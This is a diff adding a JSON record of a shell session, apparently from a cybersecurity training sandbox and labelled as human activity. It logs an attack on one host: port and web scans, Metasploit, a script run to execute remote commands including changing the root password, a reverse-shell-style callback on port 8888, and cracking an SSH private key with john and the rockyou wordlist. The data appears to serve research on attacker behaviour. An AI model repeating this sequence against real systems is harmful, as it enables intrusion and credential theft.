@@ -1,0 +1,587 @@
+{
+ "session_id": "svabensky-Locust_3302_2022-05-04_sandbox-653-0",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1651646595.874,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "nmap -v  172.18.1.5",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "nmap -v  172.18.1.5 -sv",
+   "t_start": 105.71199989318848,
+   "t_enter": 105.71199989318848,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "nmap -v -sv  172.18.1.5",
+   "t_start": 138.58200001716614,
+   "t_enter": 138.58200001716614,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "nmap -v -sV  172.18.1.5",
+   "t_start": 192.10599994659424,
+   "t_enter": 192.10599994659424,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "nikto -h  172.18.1.5",
+   "t_start": 242.42999982833862,
+   "t_enter": 242.42999982833862,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "metasploit",
+   "t_start": 404.1599998474121,
+   "t_enter": 404.1599998474121,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "msf",
+   "t_start": 423.67400002479553,
+   "t_enter": 423.67400002479553,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 7,
+   "text": "msfconsole",
+   "t_start": 799.7749998569489,
+   "t_enter": 799.7749998569489,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 8,
+   "text": "nmap -v -sV  172.18.1.5",
+   "t_start": 844.2289998531342,
+   "t_enter": 844.2289998531342,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 9,
+   "text": "msfconsole",
+   "t_start": 967.7589998245239,
+   "t_enter": 967.7589998245239,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 10,
+   "text": "nmap -sV 172.18.1.5",
+   "t_start": 1006.8680000305176,
+   "t_enter": 1006.8680000305176,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 11,
+   "text": "nmap -sV 172.18.1.5",
+   "t_start": 1047.2939999103546,
+   "t_enter": 1047.2939999103546,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 12,
+   "text": "nano test.sh",
+   "t_start": 1375.0549998283386,
+   "t_enter": 1375.0549998283386,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 13,
+   "text": "ls",
+   "t_start": 1383.5319998264313,
+   "t_enter": 1383.5319998264313,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 14,
+   "text": "cat ssh2john.py",
+   "t_start": 1390.983999967575,
+   "t_enter": 1390.983999967575,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 15,
+   "text": "sh test.sh http:172.18.1.5:10000",
+   "t_start": 1406.6789999008179,
+   "t_enter": 1406.6789999008179,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 16,
+   "text": "sh test.sh http://172.18.1.5:10000",
+   "t_start": 1417.6989998817444,
+   "t_enter": 1417.6989998817444,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 17,
+   "text": "nano test.py",
+   "t_start": 1563.641000032425,
+   "t_enter": 1563.641000032425,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 18,
+   "text": "python test.py",
+   "t_start": 1587.5969998836517,
+   "t_enter": 1587.5969998836517,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 19,
+   "text": "pythoon",
+   "t_start": 1591.329999923706,
+   "t_enter": 1591.329999923706,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 20,
+   "text": "python3 test.py",
+   "t_start": 1596.0899999141693,
+   "t_enter": 1596.0899999141693,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 21,
+   "text": "python test.py ls",
+   "t_start": 1612.646999835968,
+   "t_enter": 1612.646999835968,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 22,
+   "text": "nano test.py",
+   "t_start": 1648.7669999599457,
+   "t_enter": 1648.7669999599457,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 23,
+   "text": "nano test.py",
+   "t_start": 1652.0,
+   "t_enter": 1652.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 24,
+   "text": "python test.py ls",
+   "t_start": 1656.191999912262,
+   "t_enter": 1656.191999912262,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 25,
+   "text": "python test.py http://172.18.1.5:10000 ls",
+   "t_start": 1677.96599984169,
+   "t_enter": 1677.96599984169,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 26,
+   "text": "python test.py http://172.18.1.5:10000 sudo passwd root",
+   "t_start": 1756.787999868393,
+   "t_enter": 1756.787999868393,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 27,
+   "text": "python test.py http://172.18.1.5:10000 ls /root/",
+   "t_start": 1837.4629998207092,
+   "t_enter": 1837.4629998207092,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 28,
+   "text": "python test.py http://172.18.1.5:10000 \" ls /root/\"",
+   "t_start": 1870.2869999408722,
+   "t_enter": 1870.2869999408722,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 29,
+   "text": "python test.py http://172.18.1.5:10000 \" ls /root/\"",
+   "t_start": 1877.901999950409,
+   "t_enter": 1877.901999950409,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 30,
+   "text": "python test.py http://172.18.1.5:10000 \"sudo passwd root\"",
+   "t_start": 1908.1799998283386,
+   "t_enter": 1908.1799998283386,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 31,
+   "text": "ssh root@172.18.1.5",
+   "t_start": 1932.444000005722,
+   "t_enter": 1932.444000005722,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 32,
+   "text": "ls /root",
+   "t_start": 2026.5460000038147,
+   "t_enter": 2026.5460000038147,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 33,
+   "text": "ls",
+   "t_start": 2039.7170000076294,
+   "t_enter": 2039.7170000076294,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 34,
+   "text": "ls -all",
+   "t_start": 2043.4889998435974,
+   "t_enter": 2043.4889998435974,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 35,
+   "text": "ls .ssh",
+   "t_start": 2048.1569998264313,
+   "t_enter": 2048.1569998264313,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 36,
+   "text": "cat test.py",
+   "t_start": 2122.8259999752045,
+   "t_enter": 2122.8259999752045,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 37,
+   "text": "cat test.py",
+   "t_start": 2138.2109999656677,
+   "t_enter": 2138.2109999656677,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 38,
+   "text": "su root@172.18.1.5",
+   "t_start": 2282.1129999160767,
+   "t_enter": 2282.1129999160767,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 39,
+   "text": "test2",
+   "t_start": 2284.632999897003,
+   "t_enter": 2284.632999897003,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 40,
+   "text": "ssh root@172.18.1.5",
+   "t_start": 2431.0499999523163,
+   "t_enter": 2431.0499999523163,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 41,
+   "text": "nano test.py",
+   "t_start": 2445.2699999809265,
+   "t_enter": 2445.2699999809265,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 42,
+   "text": "python test.py",
+   "t_start": 2448.6959998607635,
+   "t_enter": 2448.6959998607635,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 43,
+   "text": "rm test.py",
+   "t_start": 2487.651000022888,
+   "t_enter": 2487.651000022888,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 44,
+   "text": "nano test.py",
+   "t_start": 2493.4359998703003,
+   "t_enter": 2493.4359998703003,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 45,
+   "text": "python test.py",
+   "t_start": 2497.369999885559,
+   "t_enter": 2497.369999885559,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 46,
+   "text": "python test.py",
+   "t_start": 2500.830999851227,
+   "t_enter": 2500.830999851227,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 47,
+   "text": "python3 test.py",
+   "t_start": 2506.8959999084473,
+   "t_enter": 2506.8959999084473,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 48,
+   "text": "python3 test.py -t http://172.18.1.5:10000",
+   "t_start": 2551.065999984741,
+   "t_enter": 2551.065999984741,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 49,
+   "text": "python3 test.py -t http://172.18.1.5:10000 -l 172.16.1.3 -p 8888",
+   "t_start": 2594.9859998226166,
+   "t_enter": 2594.9859998226166,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 50,
+   "text": "python3 test.py -t http://172.18.1.5:10000 -l 172.16.1.3 -p 8888",
+   "t_start": 2598.010999917984,
+   "t_enter": 2598.010999917984,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 51,
+   "text": "python3 test.py -h",
+   "t_start": 2607.0789999961853,
+   "t_enter": 2607.0789999961853,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 52,
+   "text": "ifconfig -a",
+   "t_start": 2614.662999868393,
+   "t_enter": 2614.662999868393,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 53,
+   "text": "python3 test.py -t http://172.18.1.5:10000 -l 192.168.130.211 -p 8888",
+   "t_start": 2638.257999897003,
+   "t_enter": 2638.257999897003,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 54,
+   "text": "python3 test.py -t http://172.18.1.5:10000 -l 127.0.0.1 -p 8888",
+   "t_start": 2651.46599984169,
+   "t_enter": 2651.46599984169,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 55,
+   "text": "msfconsole",
+   "t_start": 3674.0729999542236,
+   "t_enter": 3674.0729999542236,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 56,
+   "text": "nano ssh",
+   "t_start": 3683.6050000190735,
+   "t_enter": 3683.6050000190735,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 57,
+   "text": "python3 ssh2john.py id_rsa > hash",
+   "t_start": 3695.5899999141693,
+   "t_enter": 3695.5899999141693,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 58,
+   "text": "john --wordlist=/usr/share/wordlists/rockyou.txt hash",
+   "t_start": 3705.2089998722076,
+   "t_enter": 3705.2089998722076,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 59,
+   "text": "ls",
+   "t_start": 3709.0889999866486,
+   "t_enter": 3709.0889999866486,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 60,
+   "text": "cat hash",
+   "t_start": 3725.023999929428,
+   "t_enter": 3725.023999929428,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 61,
+   "text": "mv ssh id_rsa",
+   "t_start": 3734.1459999084473,
+   "t_enter": 3734.1459999084473,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 62,
+   "text": "python3 ssh2john.py id_rsa > hash",
+   "t_start": 3738.154000043869,
+   "t_enter": 3738.154000043869,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 63,
+   "text": "cat id_rsa",
+   "t_start": 3744.8289999961853,
+   "t_enter": 3744.8289999961853,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "human"
+}
